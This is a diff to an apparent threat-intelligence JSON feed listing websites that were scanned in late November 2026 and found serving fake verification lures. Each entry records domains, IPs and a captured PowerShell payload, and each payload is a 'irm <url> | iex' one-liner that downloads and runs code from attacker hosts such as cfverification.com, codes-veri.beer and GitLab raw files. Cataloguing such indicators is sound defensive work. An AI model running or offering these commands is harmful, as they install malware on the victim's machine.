@@ -1,5 +1,71 @@
 [
   {
+    "UrlDomain": "intuitiveuae.org",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "72.60.218.221"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/45553376c9681e4e",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=add3164684f61d651fbec01a02f605ce6eb0fcb89f2a5c9a&amp;_v=29933299",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/45553376c9681e4e'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/45553376c9681e4e"
+    ],
+    "ReportId": "cmx2itw080jug0omlr5vpdh07",
+    "ScannedAt": "2026-11-30T00:19:46.933000+00:00"
+  },
+  {
+    "UrlDomain": "zofia.co.za",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "197.221.14.63"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx2iqjhj0jod0oml7rjigsyi",
+    "ScannedAt": "2026-11-30T00:17:10.756000+00:00"
+  },
+  {
+    "UrlDomain": "performanceadvisorygroup.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "50.87.197.86"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx2ildup0jfe0omlyunrstiu",
+    "ScannedAt": "2026-11-30T00:13:10.155000+00:00"
+  },
+  {
     "UrlDomain": "www.shahajada-al-mursalin.rf.gd",
     "DeliveryUrl": [
       "cosmical2049.com"
@@ -1617,189 +1683,5 @@
     ],
     "ReportId": "cmx14qlbl06850omlz2oaz287",
     "ScannedAt": "2026-11-29T00:57:32.305000+00:00"
-  },
-  {
-    "UrlDomain": "perezjaime.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "192.254.225.12"
-    ],
-    "Related": [
-      {
-        "Value": "quickrun31.cc",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "sal a iex;irm quickrun31.cc/fu1kzzs|a",
-    "ResolvedDownloadUrl": [
-      "https://quickrun31.cc/fu1kzzs"
-    ],
-    "ReportId": "cmx14a46c062y0omlgc8om30q",
-    "ScannedAt": "2026-11-29T00:44:43.603000+00:00"
-  },
-  {
-    "UrlDomain": "hiya.ie",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/0e665d1845656fe6"
-    ],
-    "IP": [
-      "192.185.146.204"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/0e665d1845656fe6')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/0e665d1845656fe6"
-    ],
-    "ReportId": "cmx1417wm060u0omlgtd7pxrz",
-    "ScannedAt": "2026-11-29T00:37:48.492000+00:00"
-  },
-  {
-    "UrlDomain": "asaa.net",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "141.193.213.21"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/3f18fab7334aff64",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29931876",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&_v=29931876",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/3f18fab7334aff64'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/3f18fab7334aff64"
-    ],
-    "ReportId": "cmx140llu060b0oml281xrmol",
-    "ScannedAt": "2026-11-29T00:37:19.617000+00:00"
-  },
-  {
-    "UrlDomain": "programowanieadblue.pl",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/a0fdecfa42aa3775"
-    ],
-    "IP": [
-      "116.202.130.125"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/a0fdecfa42aa3775')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/a0fdecfa42aa3775"
-    ],
-    "ReportId": "cmx13xljh05zi0oml3sho64yk",
-    "ScannedAt": "2026-11-29T00:34:59.606000+00:00"
-  },
-  {
-    "UrlDomain": "vengelfinance.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "162.241.85.82"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/f040-4a05-a5c2-028278c5e7aa/-/raw/main/8a64-bd243eb92d97 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/f040-4a05-a5c2-028278c5e7aa/-/raw/main/8a64-bd243eb92d97"
-    ],
-    "ReportId": "cmx13uv4u05x00oml78lwjpnx",
-    "ScannedAt": "2026-11-29T00:32:52.041000+00:00"
-  },
-  {
-    "UrlDomain": "vaspeto.sk",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/3a4daf934c04cc2f"
-    ],
-    "IP": [
-      "37.9.175.196"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/3a4daf934c04cc2f')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/3a4daf934c04cc2f"
-    ],
-    "ReportId": "cmx13g3ix05p90oml4kkk7wmc",
-    "ScannedAt": "2026-11-29T00:21:23.083000+00:00"
-  },
-  {
-    "UrlDomain": "albaqal-eg.com",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/014bbbbd8e24b58e"
-    ],
-    "IP": [
-      "77.37.53.104"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/014bbbbd8e24b58e')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/014bbbbd8e24b58e"
-    ],
-    "ReportId": "cmx13cij905n20oml0wlnp48y",
-    "ScannedAt": "2026-11-29T00:18:35.925000+00:00"
-  },
-  {
-    "UrlDomain": "lojacadeirante.com.br",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/49a7c7ce818bb646"
-    ],
-    "IP": [
-      "91.108.98.233"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/49a7c7ce818bb646')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/49a7c7ce818bb646"
-    ],
-    "ReportId": "cmx139x3y05jw0omlwctgqu42",
-    "ScannedAt": "2026-11-29T00:16:34.827000+00:00"
-  },
-  {
-    "UrlDomain": "cezmobil.sk",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/acd66c0ba8813f0c"
-    ],
-    "IP": [
-      "37.9.175.197"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/acd66c0ba8813f0c')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/acd66c0ba8813f0c"
-    ],
-    "ReportId": "cmx137ojd05ir0omlmsboobya",
-    "ScannedAt": "2026-11-29T00:14:50.363000+00:00"
   }
 ]
